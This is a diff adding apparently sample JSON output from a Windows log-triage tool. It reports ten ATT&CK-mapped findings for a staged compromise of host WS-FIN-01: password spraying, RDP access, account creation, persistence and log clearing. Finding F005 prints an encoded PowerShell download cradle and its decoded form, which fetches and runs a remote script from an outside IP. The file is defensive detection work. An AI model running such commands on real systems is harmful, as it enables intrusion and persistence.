@@ -1,0 +1,228 @@
+{
+  "tool": "winlog-triage 0.1.0",
+  "input": {
+    "path": "samples/compromise_story.jsonl",
+    "sha256": "5f0650c319e13781c4d4803ffa31dcfeb3ac5f9db8565ae881c0206ffdeb231d",
+    "lines": 34,
+    "events": 33,
+    "rejected": [
+      {
+        "line": 34,
+        "error": "Expecting value: line 2 column 1 (char 51)"
+      }
+    ]
+  },
+  "findings": [
+    {
+      "id": "F001",
+      "rule": "service_install",
+      "title": "New service installed",
+      "severity": "low",
+      "attack_technique": "T1543.003",
+      "attack_tactic": "Persistence",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T01:56:00Z",
+      "last_seen": "2026-12-01T01:56:00Z",
+      "summary": "Service 'AdobeARMservice' -> \"C:\\Program Files (x86)\\Common Files\\Adobe\\ARM\\1.0\\armsvc.exe\"",
+      "details": {
+        "service": "AdobeARMservice",
+        "image_path": "\"C:\\Program Files (x86)\\Common Files\\Adobe\\ARM\\1.0\\armsvc.exe\""
+      },
+      "evidence_record_ids": [
+        52006
+      ]
+    },
+    {
+      "id": "F002",
+      "rule": "bruteforce",
+      "title": "Password spraying",
+      "severity": "high",
+      "attack_technique": "T1110.003",
+      "attack_tactic": "Credential Access",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T02:14:00Z",
+      "last_seen": "2026-12-01T02:15:44Z",
+      "summary": "14 failed logons from 203.0.113.45 against 6 account(s) in 104s",
+      "details": {
+        "source": "203.0.113.45",
+        "accounts": "admin, administrator, guest, jdoe, svc_backup, test",
+        "external_source": "True"
+      },
+      "evidence_record_ids": [
+        52008,
+        52009,
+        52010,
+        52011,
+        52012,
+        52013,
+        52014,
+        52015,
+        52016,
+        52017,
+        52018,
+        52019,
+        52020,
+        52021
+      ]
+    },
+    {
+      "id": "F003",
+      "rule": "success_after_failures",
+      "title": "Successful logon after repeated failures",
+      "severity": "critical",
+      "attack_technique": "T1078",
+      "attack_tactic": "Initial Access",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T02:14:00Z",
+      "last_seen": "2026-12-01T02:16:40Z",
+      "summary": "svc_backup logged on (RemoteInteractive (RDP)) from 203.0.113.45 after 14 failures",
+      "details": {
+        "account": "svc_backup",
+        "source": "203.0.113.45",
+        "logon_id": "0x7F2C11",
+        "failures_before_success": "14"
+      },
+      "evidence_record_ids": [
+        52019,
+        52020,
+        52021,
+        52022
+      ]
+    },
+    {
+      "id": "F004",
+      "rule": "external_rdp",
+      "title": "RDP logon from a public IP address",
+      "severity": "medium",
+      "attack_technique": "T1133",
+      "attack_tactic": "Initial Access",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T02:16:40Z",
+      "last_seen": "2026-12-01T02:16:40Z",
+      "summary": "svc_backup via RDP from 203.0.113.45",
+      "details": {
+        "account": "svc_backup",
+        "source": "203.0.113.45"
+      },
+      "evidence_record_ids": [
+        52022
+      ]
+    },
+    {
+      "id": "F005",
+      "rule": "suspicious_powershell",
+      "title": "Obfuscated or download-cradle PowerShell",
+      "severity": "high",
+      "attack_technique": "T1059.001",
+      "attack_tactic": "Execution",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T02:19:00Z",
+      "last_seen": "2026-12-01T02:19:00Z",
+      "summary": "svc_backup ran PowerShell that decodes to: IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.23/a.ps1')",
+      "details": {
+        "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIAMwAvAGEALgBwAHMAMQAnACkA",
+        "parent": "C:\\Windows\\System32\\cmd.exe",
+        "decoded_command": "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.23/a.ps1')",
+        "indicators": "-nop, -w hidden, downloadstring, iex"
+      },
+      "evidence_record_ids": [
+        52025
+      ]
+    },
+    {
+      "id": "F006",
+      "rule": "account_created",
+      "title": "User account created",
+      "severity": "medium",
+      "attack_technique": "T1136.001",
+      "attack_tactic": "Persistence",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T02:20:00Z",
+      "last_seen": "2026-12-01T02:20:00Z",
+      "summary": "svc_backup created account support_adm",
+      "details": {
+        "new_account": "support_adm",
+        "by": "svc_backup"
+      },
+      "evidence_record_ids": [
+        52026
+      ]
+    },
+    {
+      "id": "F007",
+      "rule": "privileged_group_add",
+      "title": "Account added to Administrators",
+      "severity": "high",
+      "attack_technique": "T1098",
+      "attack_tactic": "Privilege Escalation",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T02:20:30Z",
+      "last_seen": "2026-12-01T02:20:30Z",
+      "summary": "svc_backup added WS-FIN-01\\support_adm to Administrators",
+      "details": {
+        "group": "Administrators",
+        "member": "WS-FIN-01\\support_adm",
+        "by": "svc_backup"
+      },
+      "evidence_record_ids": [
+        52027
+      ]
+    },
+    {
+      "id": "F008",
+      "rule": "service_install",
+      "title": "New service installed",
+      "severity": "high",
+      "attack_technique": "T1543.003",
+      "attack_tactic": "Persistence",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T02:22:00Z",
+      "last_seen": "2026-12-01T02:22:00Z",
+      "summary": "Service 'WinUpdateSvc' -> C:\\ProgramData\\winupd.exe (runs from a user-writable path or a script host)",
+      "details": {
+        "service": "WinUpdateSvc",
+        "image_path": "C:\\ProgramData\\winupd.exe"
+      },
+      "evidence_record_ids": [
+        52028
+      ]
+    },
+    {
+      "id": "F009",
+      "rule": "scheduled_task",
+      "title": "Scheduled task created",
+      "severity": "high",
+      "attack_technique": "T1053.005",
+      "attack_tactic": "Persistence",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T02:23:00Z",
+      "last_seen": "2026-12-01T02:23:00Z",
+      "summary": "svc_backup created task \\Microsoft\\Windows\\UpdateCheck running powershell.exe -w hidden -f C:\\Users\\Public\\upd.ps1",
+      "details": {
+        "task": "\\Microsoft\\Windows\\UpdateCheck",
+        "command": "powershell.exe -w hidden -f C:\\Users\\Public\\upd.ps1"
+      },
+      "evidence_record_ids": [
+        52029
+      ]
+    },
+    {
+      "id": "F010",
+      "rule": "log_cleared",
+      "title": "Event log cleared",
+      "severity": "high",
+      "attack_technique": "T1070.001",
+      "attack_tactic": "Defense Evasion",
+      "computer": "WS-FIN-01",
+      "first_seen": "2026-12-01T02:25:00Z",
+      "last_seen": "2026-12-01T02:25:00Z",
+      "summary": "Security log cleared by svc_backup. Events before this point may be missing.",
+      "details": {
+        "account": "svc_backup"
+      },
+      "evidence_record_ids": [
+        52030
+      ]
+    }
+  ]
+}
